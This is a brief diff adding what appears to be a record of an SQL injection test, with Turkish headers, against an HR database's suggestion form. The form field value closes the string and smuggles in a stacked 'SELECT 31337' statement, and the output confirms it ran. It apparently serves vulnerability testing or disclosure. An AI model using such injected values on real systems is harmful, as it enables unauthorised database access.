@@ -1,0 +1,11 @@
+--- Uygulamanin kurdugu SORGU ---
+INSERT INTO dbo.SUGGESTION (NAMESURNAME,DATE_,SUGGESTIONTEXT) VALUES ('x',GETDATE(),'test') SELECT 31337; --');SELECT @@IDENTITY AS ID;
+--- SONUC ---
+Changed database context to 'HR'.
+
+(1 rows affected)
+ 
+-
+31337
+
+(1 rows affected)
